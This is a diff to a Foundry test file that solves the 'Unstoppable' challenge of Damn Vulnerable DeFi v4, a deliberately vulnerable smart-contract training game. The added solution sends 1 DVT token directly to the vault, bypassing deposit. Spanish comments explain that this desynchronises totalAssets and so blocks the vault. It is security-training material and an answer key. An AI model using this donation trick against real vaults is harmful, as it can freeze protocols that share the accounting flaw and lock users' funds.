@@ -1,6 +1,6 @@
 // SPDX-License-Identifier: MIT
 // Damn Vulnerable DeFi v4 (https://damnvulnerabledefi.xyz)
-pragma solidity =0.8.25;
+pragma solidity ^0.8.0;
 
 import {Test, console} from "forge-std/Test.sol";
 import {DamnValuableToken} from "../../src/DamnValuableToken.sol";
@@ -90,10 +90,11 @@ contract UnstoppableChallenge is Test {
     /**
      * CODE YOUR SOLUTION HERE
      */
-    function test_unstoppable() public checkSolvedByPlayer {
-        
-    }
-
+function test_unstoppable() public checkSolvedByPlayer {
+    // El bug: mandar tokens directo al vault desincroniza totalAssets
+    // 1 DVT directo al vault (sin pasar por deposit)
+    token.transfer(address(vault), 1);
+}
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
      */
